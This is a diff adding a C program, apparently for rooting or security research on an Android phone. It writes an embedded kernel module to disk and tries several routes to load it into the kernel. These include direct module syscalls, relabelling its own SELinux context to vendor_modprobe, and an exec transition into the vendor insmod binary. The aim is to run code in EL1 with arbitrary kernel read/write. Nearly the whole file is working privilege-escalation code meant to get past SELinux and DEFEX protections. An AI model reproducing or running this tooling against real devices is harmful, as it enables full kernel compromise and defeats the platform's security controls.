@@ -1,0 +1,286 @@
+/*
+ * pa1q EL1 loader.
+ *
+ * Embeds pa1q_el1.ko, built against android15-6.6 for this phone:
+ *   - vermagic suffix matches the running kernel,
+ *   - __versions carries the exact CRCs extracted from the phone's vmlinux,
+ *   - ctor/this_module size and offsets match the phone's struct module BTF.
+ *
+ *   load succeeds  -> our init ran in EL1 and read/wrote kernel memory.
+ *   EPERM          -> environmental refusal (DEFEX / SELinux / caps).
+ *   ENOEXEC        -> image/vermagic rejected (should not happen).
+ *   EKEYREJECTED   -> signature enforced (should not happen).
+ *
+ * The module prints its proof to dmesg, then this loader rmmods it.
+ */
+#define _GNU_SOURCE
+#include <errno.h>
+#include <fcntl.h>
+#include <signal.h>
+#include <stdarg.h>
+#include <stdio.h>
+#include <stdlib.h>
+#include <string.h>
+#include <sys/stat.h>
+#include <sys/syscall.h>
+#include <sys/types.h>
+#include <sys/utsname.h>
+#include <sys/wait.h>
+#include <unistd.h>
+
+#include "ko_img.h"
+
+#ifndef KO_PATH
+#define KO_PATH "/data/local/tmp/pa1q_el1.ko"
+#endif
+#define MOD_NAME "pa1q_el1"
+
+static const char *ctx_vendor = "u:r:vendor_modprobe:s0";
+
+static void say(const char *fmt, ...) {
+    va_list ap;
+    va_start(ap, fmt);
+    vprintf(fmt, ap);
+    va_end(ap);
+    fflush(stdout);
+}
+
+static int read_file(const char *path, char *buf, size_t n) {
+    int fd = open(path, O_RDONLY | O_CLOEXEC);
+    if (fd < 0) return -1;
+    ssize_t r = read(fd, buf, n - 1);
+    close(fd);
+    if (r < 0) return -1;
+    buf[r] = 0;
+    while (r > 0 && (buf[r - 1] == '\n' || buf[r - 1] == '\r')) buf[--r] = 0;
+    return (int)r;
+}
+
+static int write_file(const char *path, const char *s) {
+    int fd = open(path, O_WRONLY | O_CLOEXEC);
+    if (fd < 0) return -1;
+    ssize_t w = write(fd, s, strlen(s));
+    int e = errno;
+    close(fd);
+    if (w != (ssize_t)strlen(s)) { errno = e; return -1; }
+    return 0;
+}
+
+static int module_loaded(void) {
+    struct stat st;
+    return stat("/sys/module/" MOD_NAME, &st) == 0;
+}
+
+static const char *errname(int e) {
+    switch (e) {
+    case 0: return "OK";
+    case EPERM: return "EPERM (permission / DEFEX / SELinux / caps)";
+    case EACCES: return "EACCES (permission)";
+    case ENOEXEC: return "ENOEXEC (bad image / vermagic)";
+    case EKEYREJECTED: return "EKEYREJECTED (signature)";
+    case EEXIST: return "EEXIST (already loaded)";
+    case EINVAL: return "EINVAL";
+    case EBADF: return "EBADF";
+    case ENOMEM: return "ENOMEM";
+    case ENOENT: return "ENOENT";
+    case ENOSYS: return "ENOSYS (no syscall support)";
+    case EOPNOTSUPP: return "EOPNOTSUPP";
+    default: return "other";
+    }
+}
+
+/* Read the kernel ring buffer and print the lines that explain a refusal. */
+static void dump_klog(void) {
+    static char buf[1 << 18];
+    long n = syscall(SYS_syslog, 3 /* READ_ALL */, buf, sizeof(buf) - 1);
+    if (n <= 0) {
+        say("klog: unavailable (syslog=%ld errno=%d)\n", n, errno);
+        return;
+    }
+    buf[n] = 0;
+    say("\n-- kernel log (module-related) --\n");
+    int shown = 0;
+    char *save = NULL;
+    for (char *line = strtok_r(buf, "\n", &save); line && shown < 25;
+         line = strtok_r(NULL, "\n", &save)) {
+        if (strcasestr(line, "module") || strcasestr(line, "pa1q") ||
+            strcasestr(line, "vermagic") || strcasestr(line, "defex") ||
+            strcasestr(line, "sig")) {
+            say("%s\n", line);
+            shown++;
+        }
+    }
+    if (!shown) say("(no matching lines)\n");
+}
+
+static int try_finit(int fd) {
+    errno = 0;
+    long r = syscall(SYS_finit_module, fd, "", 0);
+    return r < 0 ? errno : 0;
+}
+
+static int try_init_module(void) {
+    errno = 0;
+    long r = syscall(SYS_init_module, ko_img, (unsigned long)ko_img_len, "");
+    return r < 0 ? errno : 0;
+}
+
+/* Change this process's SELinux label (only works while permissive). */
+static int set_current(const char *ctx) {
+    return write_file("/proc/self/attr/current", ctx);
+}
+
+/* Child execs the system insmod with an exec transition, like DirtyFrag does. */
+static int try_exec_insmod(void) {
+    pid_t pid = fork();
+    if (pid < 0) return errno;
+    if (pid == 0) {
+        /* attr/exec only takes effect on the next execve(). */
+        write_file("/proc/self/attr/exec", ctx_vendor);
+        char *argv[] = { "/vendor/bin/insmod", KO_PATH, NULL };
+        char *envp[] = { "PATH=/system/bin:/vendor/bin", NULL };
+        execve(argv[0], argv, envp);
+        _exit(127);
+    }
+    int st = 0;
+    waitpid(pid, &st, 0);
+    if (WIFEXITED(st)) return WEXITSTATUS(st) ? -1 : 0;
+    return -1;
+}
+
+static void write_ko(void) {
+    int fd = open(KO_PATH, O_WRONLY | O_CREAT | O_TRUNC | O_CLOEXEC, 0644);
+    if (fd < 0) {
+        say("cannot create %s: %s\n", KO_PATH, strerror(errno));
+        return;
+    }
+    ssize_t w = write(fd, ko_img, ko_img_len);
+    close(fd);
+    if (w != (ssize_t)ko_img_len)
+        say("short write to %s\n", KO_PATH);
+    else
+        chmod(KO_PATH, 0644);
+}
+
+int main(void) {
+    struct utsname u;
+    char tmp[256];
+
+    setvbuf(stdout, NULL, _IONBF, 0);
+    say("=== pa1q module-load probe ===\n");
+
+    if (uname(&u) == 0)
+        say("uname: %s %s %s\n", u.sysname, u.release, u.machine);
+    say("uid=%d euid=%d\n", getuid(), geteuid());
+
+    if (read_file("/proc/self/attr/current", tmp, sizeof tmp) >= 0)
+        say("selinux ctx: %s\n", tmp);
+    if (read_file("/sys/fs/selinux/enforce", tmp, sizeof tmp) >= 0)
+        say("selinux enforce: %s\n", tmp);
+    if (read_file("/proc/sys/kernel/modules_disabled", tmp, sizeof tmp) >= 0)
+        say("modules_disabled: %s\n", tmp);
+
+    int pre = module_loaded();
+    say("module %s already loaded: %s\n", MOD_NAME, pre ? "yes" : "no");
+    if (pre) {
+        say("\nRESULT: module loading already works on this boot "
+            "(an LKM is live).\n");
+        say("No need to probe further; leaving it alone.\n");
+        return 0;
+    }
+
+    write_ko();
+    int fd = open(KO_PATH, O_RDONLY | O_CLOEXEC | O_NOFOLLOW);
+    if (fd < 0) {
+        say("cannot open %s: %s\n", KO_PATH, strerror(errno));
+        return 1;
+    }
+
+    int rc = 0;
+    int first_err = 0;
+    const char *how = NULL;
+
+    say("\n[1] finit_module(fd) from current context\n");
+    rc = try_finit(fd);
+    if (rc && !first_err) first_err = rc;
+    say("    -> %d %s\n", rc, errname(rc));
+    if (!rc) how = "finit_module, current context";
+
+    if (rc) {
+        say("[2] init_module(image) from current context\n");
+        rc = try_init_module();
+        if (rc && !first_err) first_err = rc;
+        say("    -> %d %s\n", rc, errname(rc));
+        if (!rc) how = "init_module, current context";
+    }
+
+    if (rc) {
+        say("[3] setcon(%s) then finit_module\n", ctx_vendor);
+        pid_t pid = fork();
+        if (pid == 0) {
+            if (set_current(ctx_vendor) != 0) {
+                say("    setcon failed: %s\n", strerror(errno));
+                _exit(2);
+            }
+            int e = try_finit(fd);
+            say("    -> %d %s\n", e, errname(e));
+            _exit(e ? 1 : 0);
+        }
+        int st = 0;
+        waitpid(pid, &st, 0);
+        if (WIFEXITED(st) && WEXITSTATUS(st) == 0) {
+            rc = 0;
+            how = "finit_module as vendor_modprobe";
+        } else {
+            rc = EPERM;
+            if (!first_err) first_err = EPERM;
+        }
+    }
+
+    if (rc) {
+        say("[4] exec /vendor/bin/insmod with exec transition\n");
+        int e = try_exec_insmod();
+        if (e == 0 && module_loaded()) {
+            rc = 0;
+            how = "insmod as vendor_modprobe";
+        } else {
+            say("    -> failed (%s)\n", strerror(errno ? errno : EPERM));
+            rc = EPERM;
+            if (!first_err) first_err = EPERM;
+        }
+    }
+
+    close(fd);
+
+    int loaded = module_loaded();
+    if (!rc && loaded) {
+        say("\nloaded as /sys/module/%s\n", MOD_NAME);
+        say("unloading again...\n");
+        errno = 0;
+        long d = syscall(SYS_delete_module, MOD_NAME, O_NONBLOCK);
+        say("    delete_module -> %ld %s\n", d, d < 0 ? strerror(errno) : "OK");
+        if (module_loaded())
+            say("    WARNING: still loaded; reboot clears it\n");
+    } else if (!rc && !loaded) {
+        say("\nsyscall returned success but no /sys/module/%s "
+            "(unexpected)\n", MOD_NAME);
+    }
+
+    dump_klog();
+
+    say("\n=== verdict ===\n");
+    if (!rc && (loaded || how))
+        say("MODULE INJECTION WORKS (%s)\n"
+            "The module's init ran in EL1. A loaded module can call\n"
+            "kallsyms_lookup_name and read/write any kernel address, so the\n"
+            "injector is a module -- no arbitrary-R/W exploit needed.\n",
+            how ? how : "unknown path");
+    else
+        say("MODULE INJECTION BLOCKED before init: %s\n"
+            "The image matches this kernel exactly (vermagic suffix, per-symbol\n"
+            "CRCs from its vmlinux, struct module layout identical to its BTF),\n"
+            "so a refusal is environmental: exec context, file label/DEFEX, or\n"
+            "missing CAP_SYS_MODULE.\n",
+            errname(first_err ? first_err : EPERM));
+    return 0;
+}
